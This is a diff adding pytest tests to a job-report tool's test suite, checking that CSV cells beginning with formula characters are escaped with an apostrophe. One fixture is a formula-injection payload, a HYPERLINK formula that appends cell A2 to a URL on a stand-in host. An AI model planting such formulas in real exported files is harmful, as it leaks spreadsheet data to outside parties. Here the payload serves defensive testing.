@@ -788,6 +788,56 @@ def test_simple_report_does_not_penalise_withdrawn_filings(monkeypatch, tmp_path
     assert scores["Churn"] == scores["Steady"]
 
 
+# Titles and company names come from other companies' boards. In a CSV, a value
+# that starts with =, +, -, @, a tab or a return runs as a formula once the file
+# is opened in Excel, Numbers or Google Sheets, so it is written behind an
+# apostrophe, which spreadsheets show as text.
+
+FORMULA_TITLE = '=HYPERLINK("https://x.example/?"&A2,"Software Engineer")'
+
+
+@pytest.mark.parametrize("value, written", [
+    (FORMULA_TITLE, "'" + FORMULA_TITLE),
+    ("+1 555 0100", "'+1 555 0100"),
+    ("-Remote", "'-Remote"),
+    ("@Acme", "'@Acme"),
+    ("\tTabbed", "'\tTabbed"),
+    ("\rReturned", "'\rReturned"),
+    ("Software Engineer", "Software Engineer"),
+    ("Engineer - Platform", "Engineer - Platform"),
+    (97, 97),
+    (-0.5, -0.5),
+    (None, None),
+])
+def test_a_spreadsheet_cell_cannot_start_a_formula(value, written):
+    assert ss.spreadsheet_cell(value) == written
+
+
+def test_simple_report_writes_a_formula_title_as_text(monkeypatch, tmp_path):
+    import argparse
+    import csv
+
+    monkeypatch.setattr(ss, "DB_PATH", str(tmp_path / "t.db"))
+    con = ss.connect()
+    con.execute("INSERT INTO employers (employer_norm, employer_display, certified, denied, "
+                "withdrawn, titles, states) VALUES ('acme', 'Acme Inc', 10, 0, 0, '[]', '[]')")
+    con.execute("INSERT INTO jobs (job_key, source, company, company_norm, title, location, "
+                "url, posted, description) VALUES (?,?,?,?,?,?,?,?,?)",
+                ("t:1", "test", "Acme", "acme", FORMULA_TITLE, "Austin, TX",
+                 "https://example.com/1", "2026-11-04", "Python."))
+    con.commit()
+    con.close()
+
+    out = tmp_path / "r.csv"
+    ss.cmd_report(argparse.Namespace(locations="", any_location=True, include_senior=False,
+                                     sponsors_only=False, fuzzy_cutoff=90, top=0,
+                                     out=str(out)))
+    with open(out, encoding="utf-8-sig", newline="") as fh:
+        (row,) = list(csv.DictReader(fh))
+    assert row["title"] == "'" + FORMULA_TITLE
+    assert not row["score"].startswith("'")
+
+
 # ------------------------------------------------- load-lca, several files
 #
 # DOL has published both ways: FY2025's quarterly files hold one quarter each,
